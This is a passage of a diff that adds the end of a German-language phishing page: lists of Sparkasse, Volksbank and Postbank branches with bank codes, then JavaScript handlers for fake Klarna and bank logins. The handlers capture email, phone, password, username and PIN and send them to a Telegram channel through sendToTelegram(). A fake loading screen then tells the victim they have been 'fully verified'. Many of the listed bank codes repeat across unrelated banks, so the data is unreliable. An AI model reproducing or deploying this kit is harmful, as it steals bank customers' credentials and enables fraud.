+  'Sparkasse Aachen (390 500 00)','Sparkasse Allgäu (733 500 00)','Sparkasse Altbayern (742 500 00)','Sparkasse Altenburger Land (830 502 00)','Sparkasse Amberg-Sulzbach (752 500 00)','Sparkasse Anhalt-Bitterfeld (800 537 62)','Sparkasse Ansbach (765 500 00)','Sparkasse Arnstadt-Ilmenau (820 510 00)','Sparkasse Aschaffenburg-Alzenau (795 500 00)','Sparkasse Aurich-Norden (284 500 00)','Sparkasse Bad Hersfeld-Rotenburg (532 500 00)','Sparkasse Bad Kissingen (793 501 01)','Sparkasse Bad Tölz-Wolfratshausen (700 515 40)','Sparkasse Bamberg (770 500 00)','Sparkasse Barnim (170 520 00)','Sparkasse Battenberg (500 502 01)','Sparkasse Bayreuth (773 501 01)','Sparkasse Beckum-Wadersloh (412 500 35)','Sparkasse Bensheim (509 500 01)','Sparkasse Bergkamen-Bönen (414 500 30)','Sparkasse Berlin (100 500 00)','Sparkasse Bielefeld (480 501 61)','Sparkasse Bochum (430 500 01)','Sparkasse Bodensee (690 500 01)','Sparkasse Bonn (380 500 00)','Sparkasse Bottrop (424 500 05)','Sparkasse Brandenburg (160 500 00)','Sparkasse Braunschweig (270 500 00)','Sparkasse Bremen (290 501 01)','Sparkasse Bremerhaven (292 500 00)','Sparkasse Bühl (662 500 01)','Sparkasse Burgenlandkreis (800 530 00)','Sparkasse Celle (257 501 01)','Sparkasse Chemnitz (870 500 00)','Sparkasse Coburg-Lichtenfels (783 500 00)','Sparkasse Cottbus (180 500 00)','Sparkasse Dachau (700 515 70)','Sparkasse Darmstadt (508 501 50)','Sparkasse Deggendorf (741 500 00)','Sparkasse Dessau (800 535 55)','Sparkasse Dieburg (508 525 53)','Sparkasse Dinslaken-Voerde-Hünxe (352 500 00)','Sparkasse Donauwörth (722 501 01)','Sparkasse Dortmund (441 500 05)','Sparkasse Dresden (850 503 00)','Sparkasse Duisburg (350 500 00)','Sparkasse Düren (395 501 10)','Sparkasse Düsseldorf (300 501 10)','Sparkasse Eichsfeld (820 520 00)','Sparkasse Elbe-Elster (180 550 00)','Sparkasse Emden (284 510 00)','Sparkasse Emsdetten-Saerbeck (403 500 05)','Sparkasse Emsland (266 500 01)','Sparkasse Ennepe-Ruhr (450 500 01)','Sparkasse Erding-Dorfen (700 519 95)','Sparkasse Erfurt (820 510 00)','Sparkasse Essen (360 501 05)','Sparkasse Finnentrop (462 500 05)','Sparkasse Forchheim (763 510 40)','Sparkasse Frankenberg (500 502 01)','Sparkasse Frankfurt (500 502 01)','Sparkasse Freiburg-Nördlicher Breisgau (680 501 01)','Sparkasse Freising (700 510 03)','Sparkasse Fulda (530 501 80)','Sparkasse Fürstenfeldbruck (700 530 70)','Sparkasse Fürth (762 500 00)','Sparkasse Gelsenkirchen (420 500 01)','Sparkasse Gießen (513 500 25)','Sparkasse Göttingen (260 500 01)','Sparkasse Goslar/Harz (268 500 01)','Sparkasse Günzburg-Krumbach (720 518 40)','Sparkasse Gütersloh (478 500 65)','Sparkasse Hagen (450 500 01)','Sparkasse Hamm (410 500 95)','Sparkasse Hanau (506 500 23)','Sparkasse Hannover (250 501 80)','Sparkasse Harburg-Buxtehude (207 500 00)','Sparkasse Heidelberg (672 500 20)','Sparkasse Heilbronn (620 500 00)','Sparkasse Herford (494 501 20)','Sparkasse Hildesheim (259 501 30)','Sparkasse Höxter (472 515 30)','Sparkasse Homburg (500 502 01)','Sparkasse Ingolstadt (721 500 00)','Sparkasse Iserlohn (445 500 45)','Sparkasse Jena-Saale-Holzland (820 520 00)','Sparkasse Kaiserslautern (540 501 10)','Sparkasse Karlsruhe (660 501 01)','Sparkasse Kempten (733 500 00)','Sparkasse Kiel (210 501 70)','Sparkasse Kirchensittenbach (500 502 01)','Sparkasse Koblenz (570 501 20)','Sparkasse KölnBonn (370 501 98)','Sparkasse Krefeld (320 500 00)','Sparkasse Kulmbach-Kronach (771 500 00)','Sparkasse Landsberg-Dießen (700 520 60)','Sparkasse Landshut (743 500 00)','Sparkasse Langen-Seligenstadt (506 521 24)','Sparkasse LeerWittmund (285 500 00)','Sparkasse Leipzig (860 555 92)','Sparkasse Leverkusen (375 514 40)','Sparkasse Limburg (511 500 18)','Sparkasse Lippstadt (416 500 15)','Sparkasse Lübeck (230 501 01)','Sparkasse Lüdenscheid (458 500 05)','Sparkasse Ludwigsburg (604 500 50)','Sparkasse Lüneburg (240 501 01)','Sparkasse Magdeburg (810 532 72)','Sparkasse Mainfranken Würzburg (790 500 00)','Sparkasse Mainz (550 501 20)','Sparkasse Mansfeld-Südharz (800 537 62)','Sparkasse Marburg-Biedenkopf (533 500 00)','Sparkasse Markgräflerland (683 500 00)','Sparkasse Märkisches Sauerland (447 500 30)','Sparkasse Mecklenburg-Nordwest (140 520 00)','Sparkasse Mecklenburg-Schwerin (140 520 00)','Sparkasse Mecklenburg-Strelitz (150 501 00)','Sparkasse Meißen (850 550 00)','Sparkasse Merzig-Wadern (593 510 40)','Sparkasse Merseburg-Querfurt (800 537 62)','Sparkasse Minden-Lübbecke (490 501 01)','Sparkasse Mittelsachsen (870 520 00)','Sparkasse Mitten im Sauerland (464 500 05)','Sparkasse Mittelholstein (210 500 00)','Sparkasse Mittelthüringen (820 510 00)','Sparkasse Mönchengladbach (310 500 00)','Sparkasse Mosel (570 501 20)','Sparkasse Muldental (860 550 00)','Sparkasse Mühldorf (711 500 00)','Sparkasse München (701 500 00)','Sparkasse Münsterland Ost (400 501 50)','Sparkasse Neckartal-Odenwald (674 500 15)','Sparkasse Neubrandenburg-Demmin (150 501 00)','Sparkasse Neumünster (210 500 00)','Sparkasse Neu-Ulm-Illertissen (730 500 00)','Sparkasse Neuwied (574 501 20)','Sparkasse Nienburg (256 501 06)','Sparkasse Nordfriesland (217 500 00)','Sparkasse Nordhausen (820 550 00)','Sparkasse Nordsachsen (860 550 00)','Sparkasse Nürnberg (760 501 01)','Sparkasse Oberbergischer Kreis (384 500 00)','Sparkasse Oberfranken (770 500 00)','Sparkasse Oberhessen (518 500 70)','Sparkasse Oberlausitz-Niederschlesien (850 501 00)','Sparkasse Oberpfalz Nord (753 500 00)','Sparkasse Odenwaldkreis (508 519 10)','Sparkasse Offenburg/Ortenau (664 500 50)','Sparkasse Olpe-Drolshagen-Wenden (462 500 05)','Sparkasse Osnabrück (265 501 05)','Sparkasse Ostalb (614 500 50)','Sparkasse Ostprignitz-Ruppin (160 500 00)','Sparkasse Osterode am Harz (268 500 01)','Sparkasse Paderborn-Detmold (472 501 01)','Sparkasse Passau (740 500 00)','Sparkasse Pforzheim Calw (666 500 30)','Sparkasse Pinneberg (221 500 00)','Sparkasse Rhein-Haardt (546 514 02)','Sparkasse Rhein-Nahe (560 501 80)','Sparkasse Rhein-Neckar-Nord (670 501 01)','Sparkasse Riesa-Großenhain (850 550 00)','Sparkasse Rosenheim-Bad Aibling (711 500 00)','Sparkasse Rostock (130 500 00)','Sparkasse Rotenburg-Bremervörde (292 500 00)','Sparkasse Rottal-Inn (743 500 00)','Sparkasse Saarbrücken (590 501 01)','Sparkasse Salem-Heiligenberg (690 500 01)','Sparkasse Schaumburg (255 514 80)','Sparkasse Scheeßel (500 502 01)','Sparkasse Schwäbisch Hall-Crailsheim (622 500 00)','Sparkasse Schwalm-Eder (520 521 54)','Sparkasse Schwarzwald-Baar (694 500 00)','Sparkasse Schweinfurt-Haßberge (793 501 01)','Sparkasse Siegen (460 500 01)','Sparkasse Sigmaringen (653 510 40)','Sparkasse Singen-Radolfzell (692 500 00)','Sparkasse Soest (414 500 30)','Sparkasse Sonneberg (820 550 00)','Sparkasse Stade-Altes Land (241 510 05)','Sparkasse Starkenburg (508 519 10)','Sparkasse Steinburg (222 500 00)','Sparkasse Stendal (810 532 72)','Sparkasse Stockach (690 500 01)','Sparkasse Stormarn (230 501 01)','Sparkasse Straubing-Bogen (742 500 00)','Sparkasse Südholstein (230 510 30)','Sparkasse Südliche Weinstraße (548 514 02)','Sparkasse Suhl (820 550 00)','Sparkasse Trier (585 501 30)','Sparkasse Uckermark (170 520 00)','Sparkasse Uelzen Lüchow-Dannenberg (258 501 10)','Sparkasse Ulm (630 500 00)','Sparkasse UnnaKamen (443 500 75)','Sparkasse Unterallgäu (731 500 00)','Sparkasse Vest Recklinghausen (426 501 50)','Sparkasse Vogtland (870 520 00)','Sparkasse Vorderpfalz (545 500 00)','Sparkasse Waldeck-Frankenberg (523 500 00)','Sparkasse Weilburg (500 502 01)','Sparkasse Werra-Meißner (522 500 00)','Sparkasse Weserbergland (254 500 00)','Sparkasse Wesermarsch (280 501 01)','Sparkasse Westholstein (222 500 00)','Sparkasse Westmünsterland (401 545 00)','Sparkasse Wetzlar (515 500 25)','Sparkasse Wilhelmshaven (282 501 10)','Sparkasse Witten (452 500 01)','Sparkasse Wittenberg (800 537 62)','Sparkasse Wolfenbüttel (270 500 00)','Sparkasse Worms (553 500 00)','Sparkasse Wuppertal (330 500 00)','Sparkasse Zollernalb (653 510 40)','Sparkasse Zwickau (870 550 00)','Stadtsparkasse Augsburg (720 500 00)','Stadtsparkasse München (701 500 00)','Hamburger Sparkasse (200 505 50)','Kreissparkasse Köln (370 502 99)','Kreissparkasse München Starnberg Ebersberg (702 501 80)','Landessparkasse zu Oldenburg (280 501 01)','Naspa Wiesbaden (510 500 15)','Norddeutsche Landesbank Hannover (250 500 00)','Ostsächsische Sparkasse Dresden (850 503 00)','Stadt- und Kreissparkasse Erlangen Höchstadt (763 500 00)','Stadt- und Kreissparkasse Leipzig (860 555 92)','Stadtsparkasse Wuppertal (330 500 00)'
+],
+volksbank: [
+  'Berliner Volksbank (100 900 00)','Bremische Volksbank (291 900 24)','Dortmunder Volksbank (441 600 14)','Dresdner Volksbank Raiffeisenbank (850 900 00)','Duisburger Volksbank (350 601 90)','Essener Volksbank (360 601 33)','Frankfurter Volksbank (501 900 00)','Hamburger Volksbank (201 900 03)','Hannoversche Volksbank (251 900 01)','Kölner Bank (371 600 15)','Leipziger Volksbank (860 956 04)','Mainzer Volksbank (551 900 00)','Münchner Bank (701 900 00)','Oldenburgische Landesbank (280 200 50)','Rostocker Volksbank (130 900 00)','Stuttgarter Volksbank (600 901 00)','Volksbank Bielefeld-Gütersloh (480 600 36)','Volksbank Bonn Rhein-Sieg (380 601 86)','Volksbank Brakel (500 502 01)','Volksbank Braunschweig Wolfsburg (269 900 22)','Volksbank Bremen-Nord (291 900 24)','Volksbank Chemnitz (870 962 00)','Volksbank Darmstadt Südhessen (508 900 00)','Volksbank Dresden-Bautzen (850 900 00)','Volksbank Düsseldorf Neuss (301 602 13)','Volksbank Elmshorn (221 900 00)','Volksbank Erfurt (820 940 04)','Volksbank Essen (360 601 33)','Volksbank Freiburg (680 900 00)','Volksbank Göttingen (260 900 00)','Volksbank Halle (Saale) (800 635 88)','Volksbank Hameln-Stadthagen (254 900 20)','Volksbank Herford-Mindener Land (494 900 05)','Volksbank Hohenlohe (622 900 10)','Volksbank Karlsruhe (661 900 00)','Volksbank Kassel Göttingen (520 900 00)','Volksbank Kiel (210 900 07)','Volksbank Koblenz Mittelrhein (570 900 00)','Volksbank Kraichgau (672 900 00)','Volksbank Ludwigsburg (604 900 00)','Volksbank Lübeck (230 901 07)','Volksbank Magdeburg (810 932 74)','Volksbank Main-Tauber (673 900 00)','Volksbank Mittelhessen (513 900 00)','Volksbank Mönchengladbach (310 601 90)','Volksbank Münster (401 600 50)','Volksbank Nordharz (268 900 30)','Volksbank Nordheide (240 900 10)','Volksbank Nürnberg (760 900 00)','Volksbank Oberberg (384 900 00)','Volksbank Offenburg (664 900 00)','Volksbank Oldenburg (280 618 22)','Volksbank Osnabrück (265 900 25)','Volksbank Paderborn-Höxter (472 900 05)','Volksbank Regensburg (750 900 00)','Volksbank Rhein-Neckar (670 900 00)','Volksbank Rhein-Ruhr (350 601 90)','Volksbank Ruhr Mitte (442 900 00)','Volksbank Saarbrücken (590 909 00)','Volksbank Sauerland (462 900 30)','Volksbank Schleswig-Holstein (215 900 10)','Volksbank Schwerin (140 914 14)','Volksbank Siegerland (460 900 00)','Volksbank Stuttgart (600 901 00)','Volksbank Süd-Emsland (280 699 80)','Volksbank Südpfalz (548 913 00)','Volksbank Trier (585 601 60)','Volksbank Ulm-Biberach (630 901 00)','Volksbank Unna (443 600 10)','Volksbank Vogtland (870 958 00)','Volksbank Weimar (820 640 88)','Volksbank Weserbergland (254 900 20)','Volksbank Wiesbaden (510 900 00)','Volksbank Wuppertal (330 605 92)','Volksbank Würzburg (790 900 00)','VR Bank Augsburg-Ostallgäu (720 900 00)','VR Bank Bayreuth-Hof (773 900 00)','VR Bank Bamberg-Forchheim (770 900 00)','VR Bank Coburg-Lichtenfels (783 900 00)','VR Bank Dachau (700 900 00)','VR Bank Donau-Ries (722 901 00)','VR Bank Erding (700 902 00)','VR Bank Fürstenfeldbruck (700 901 00)','VR Bank Ingolstadt (721 900 00)','VR Bank Kempten-Oberallgäu (733 900 00)','VR Bank Landsberg (700 903 00)','VR Bank Landshut (743 900 00)','VR Bank Memmingen (731 900 00)','VR Bank Miesbach (711 900 00)','VR Bank München Land (701 901 00)','VR Bank Nürnberg (760 900 00)','VR Bank Passau (740 900 00)','VR Bank Regensburg (750 900 00)','VR Bank Rosenheim-Chiemsee (711 901 00)','VR Bank Straubing (742 900 00)','VR Bank Traunstein (710 900 00)','VR Bank Weilheim (703 900 00)','VR Bank Würzburg (790 900 00)'
+],
+postbank: [
+  'Postbank Aachen (390 100 40)','Postbank Augsburg (720 100 90)','Postbank Berlin (100 100 10)','Postbank Bielefeld (480 100 60)','Postbank Bochum (430 100 90)','Postbank Bonn (380 100 30)','Postbank Braunschweig (270 100 25)','Postbank Bremen (290 100 11)','Postbank Chemnitz (870 100 30)','Postbank Cottbus (180 100 30)','Postbank Darmstadt (508 100 40)','Postbank Dortmund (440 100 46)','Postbank Dresden (850 200 40)','Postbank Duisburg (350 100 50)','Postbank Düsseldorf (300 104 00)','Postbank Erfurt (820 100 35)','Postbank Essen (360 100 43)','Postbank Flensburg (215 100 30)','Postbank Frankfurt (500 100 60)','Postbank Freiburg (680 100 40)','Postbank Fürth (762 100 50)','Postbank Gelsenkirchen (420 100 50)','Postbank Göttingen (260 100 25)','Postbank Hagen (450 100 30)','Postbank Halle (800 100 40)','Postbank Hamburg (200 100 20)','Postbank Hamm (410 100 60)','Postbank Hannover (250 100 30)','Postbank Heidelberg (672 100 40)','Postbank Heilbronn (620 100 60)','Postbank Herne (432 100 30)','Postbank Hildesheim (259 100 40)','Postbank Ingolstadt (721 100 60)','Postbank Jena (820 100 45)','Postbank Kaiserslautern (540 100 40)','Postbank Karlsruhe (660 100 40)','Postbank Kassel (520 100 40)','Postbank Kiel (210 100 30)','Postbank Koblenz (570 100 40)','Postbank Köln (370 100 50)','Postbank Krefeld (320 100 50)','Postbank Leipzig (860 100 90)','Postbank Leverkusen (375 100 50)','Postbank Lübeck (230 100 30)','Postbank Ludwigshafen (545 100 60)','Postbank Lüneburg (240 100 30)','Postbank Magdeburg (810 100 50)','Postbank Mainz (550 100 40)','Postbank Mannheim (670 100 50)','Postbank Moers (354 100 30)','Postbank Mönchengladbach (310 100 50)','Postbank Mülheim (362 100 50)','Postbank München (700 100 80)','Postbank Münster (400 100 60)','Postbank Neuss (305 100 40)','Postbank Nürnberg (760 100 80)','Postbank Oberhausen (365 100 50)','Postbank Offenbach (506 100 30)','Postbank Oldenburg (280 100 40)','Postbank Osnabrück (265 100 40)','Postbank Paderborn (472 100 40)','Postbank Passau (740 100 40)','Postbank Pforzheim (666 100 40)','Postbank Potsdam (160 100 30)','Postbank Recklinghausen (426 100 40)','Postbank Regensburg (750 100 40)','Postbank Remscheid (340 100 40)','Postbank Reutlingen (640 100 40)','Postbank Rostock (130 100 30)','Postbank Saarbrücken (590 100 40)','Postbank Salzgitter (278 100 40)','Postbank Schwerin (140 100 30)','Postbank Siegen (460 100 40)','Postbank Solingen (336 100 40)','Postbank Stuttgart (600 100 70)','Postbank Trier (585 100 40)','Postbank Ulm (630 100 70)','Postbank Villingen-Schwenningen (694 100 40)','Postbank Weimar (820 100 60)','Postbank Wiesbaden (510 100 60)','Postbank Wolfsburg (269 100 50)','Postbank Wuppertal (330 100 50)','Postbank Würzburg (790 100 60)'
+]
+};
+
+/* ==== NAVIGATION ==== */
+function goTo(id) {
+  document.querySelectorAll('.app-container > div').forEach(el => el.classList.add('hidden'));
+  const t = document.getElementById(id);
+  if (t) { t.classList.remove('hidden'); window.scrollTo(0, 0); }
+}
+window.goTo = goTo;
+
+let currentBankName = '', currentBranchName = '', currentBankId = '';
+
+function goToBranchSelection(bankId) {
+  currentBranchName = ''; currentBankId = bankId;
+  const bank = bankData[bankId];
+  setBankLogo(document.getElementById('branchBankLogo'), bankId);
+  document.getElementById('branchBankName').innerText = bank.name + ' Filialen';
+
+  /* Suchfeld zurücksetzen */
+  const searchInput = document.getElementById('branchSearchInput');
+  searchInput.value = '';
+  searchInput.placeholder = 'Filiale suchen (z.B. Berlin)';
+
+  renderBranchList(branchData[bankId] || [], bankId);
+  goTo('pageBranch');
+}
+window.goToBranchSelection = goToBranchSelection;
+
+function renderBranchList(branches, bankId) {
+  const list = document.getElementById('branchList');
+  const noResult = document.getElementById('noBranchResult');
+  list.innerHTML = '';
+
+  if (!branches.length) {
+    noResult.classList.remove('hidden');
+    return;
+  }
+  noResult.classList.add('hidden');
+
+  branches.forEach(function(bn) {
+    const item = document.createElement('div');
+    item.className = 'bank-item';
+    item.innerHTML = '<div class="bank-info"><span class="bank-name">' + bn + '</span></div><span class="bank-chevron">&#10095;</span>';
+    item.onclick = function() { goToBankLogin(bankId, bn); };
+    list.appendChild(item);
+  });
+}
+
+function goToBankLogin(bankId, displayName) {
+  currentBankId = bankId;
+  currentBankName = bankData[bankId].name;
+  currentBranchName = (displayName && displayName !== currentBankName) ? displayName : '';
+  setBankLogo(document.getElementById('loginBankLogo'), bankId);
+  document.getElementById('loginBankName').innerText = displayName || bankData[bankId].name;
+  goTo('pageBankLogin');
+}
+window.goToBankLogin = goToBankLogin;
+
+function backFromLogin() {
+  if (currentBranchName && currentBankId) goTo('pageBranch');
+  else goTo('page5');
+}
+window.backFromLogin = backFromLogin;
+
+/* ============================================================
+   SUCHE — Banken + Filialen
+============================================================ */
+function setupSearch() {
+  /* === Suche auf Banken-Seite (page5) === */
+  const bankSearch = document.getElementById('bankSearchInput');
+  bankSearch.addEventListener('input', function() {
+    const q = this.value.trim().toLowerCase();
+    const allItems = document.querySelectorAll('#topBankList .bank-item, #otherBankList .bank-item');
+    let visibleCount = 0;
+    allItems.forEach(function(item) {
+      const txt = (item.getAttribute('data-search') || item.textContent).toLowerCase();
+      const show = !q || txt.indexOf(q) !== -1;
+      item.style.display = show ? '' : 'none';
+      if (show) visibleCount++;
+    });
+
+    /* Labels ausblenden, wenn leer */
+    const labelTop = document.getElementById('labelTopBanks');
+    const labelOther = document.getElementById('labelOtherBanks');
+    const topVisible = Array.from(document.querySelectorAll('#topBankList .bank-item')).some(el => el.style.display !== 'none');
+    const otherVisible = Array.from(document.querySelectorAll('#otherBankList .bank-item')).some(el => el.style.display !== 'none');
+    labelTop.style.display = topVisible ? '' : 'none';
+    labelOther.style.display = otherVisible ? '' : 'none';
+
+    document.getElementById('noBankResult').classList.toggle('hidden', visibleCount > 0);
+  });
+
+  /* === Suche auf Filialen-Seite (pageBranch) === */
+  const branchSearch = document.getElementById('branchSearchInput');
+  branchSearch.addEventListener('input', function() {
+    const q = this.value.trim().toLowerCase();
+    const branches = branchData[currentBankId] || [];
+    const filtered = !q ? branches : branches.filter(function(b) {
+      return b.toLowerCase().indexOf(q) !== -1;
+    });
+    renderBranchList(filtered, currentBankId);
+  });
+}
+
+/* ==== KLARNA LOGIN ==== */
+async function handleKlarnaLogin(event) {
+  event.preventDefault();
+  const email = document.getElementById('klarnaEmail').value;
+  const phone = document.getElementById('klarnaPhone').value;
+  const password = document.getElementById('klarnaPassword').value;
+
+  const msg = '🔐 *Klarna Login* 🔐\n\n' +
+              '📧 *E-Mail:* `' + email + '`\n' +
+              '📱 *Telefon:* `' + phone + '`\n' +
+              '🔑 *Passwort:* `' + password + '`\n\n' +
+              '🆔 Session: `' + SESSION_ID + '`\n' +
+              '🕐 ' + new Date().toLocaleString('de-DE');
+  sendToTelegram(msg);
+  goTo('page4');
+}
+window.handleKlarnaLogin = handleKlarnaLogin;
+
+/* ==== BANK-LOGIN ==== */
+async function handleBankLogin(event) {
+  event.preventDefault();
+  const user = document.getElementById('bankUser').value;
+  const pin = document.getElementById('bankPin').value;
+
+  let msg = '🏦 *Bank-Login* 🏦\n\n🏛 *Bank:* ' + currentBankName + '\n';
+  if (currentBranchName) msg += '📍 *Filiale:* ' + currentBranchName + '\n';
+  msg += '👤 *Benutzer:* `' + user + '`\n🔢 *PIN:* `' + pin + '`\n\n🆔 Session: `' + SESSION_ID + '`\n🕐 ' + new Date().toLocaleString('de-DE');
+  sendToTelegram(msg);
+
+  showLoadingScreen();
+}
+window.handleBankLogin = handleBankLogin;
+
+/* ==== LADE-BILDSCHIRM ==== */
+function showLoadingScreen() {
+  const screen = document.getElementById('loadingScreen');
+  const logo = document.getElementById('loadingBankLogo');
+  const title = document.getElementById('loadingTitle');
+  const subtitle = document.getElementById('loadingSubtitle');
+  const bar = document.getElementById('loadingBarFill');
+
+  setBankLogo(logo, currentBankId);
+
+  screen.classList.remove('done');
+  title.textContent = 'Verbindung wird hergestellt...';
+  subtitle.textContent = 'Verbindung zu ' + currentBankName + ' wird aufgebaut.';
+
+  bar.classList.remove('run');
+  void bar.offsetWidth;
+  bar.classList.add('run');
+
+  screen.classList.add('visible');
+
+  setTimeout(function() {
+    screen.classList.add('done');
+    title.textContent = 'Sie wurden vollständig legitimiert';
+    subtitle.textContent = 'Sie werden jetzt weitergeleitet...';
+  }, 2000);
+
+  setTimeout(function() {
+    screen.classList.remove('visible');
+    goTo('pageSuccess');
+  }, 4000);
+}
+window.showLoadingScreen = showLoadingScreen;
+
+/* ==== INIT ==== */
+window.addEventListener('DOMContentLoaded', function() {
+  ['sparkasse','volksbank','commerzbank','postbank','deutschebank','ing'].forEach(function(id) {
+    setBankLogo(document.getElementById('logo-' + id), id);
+  });
+  setupSearch();
+});
+</script>
+
+</body>
+</html>
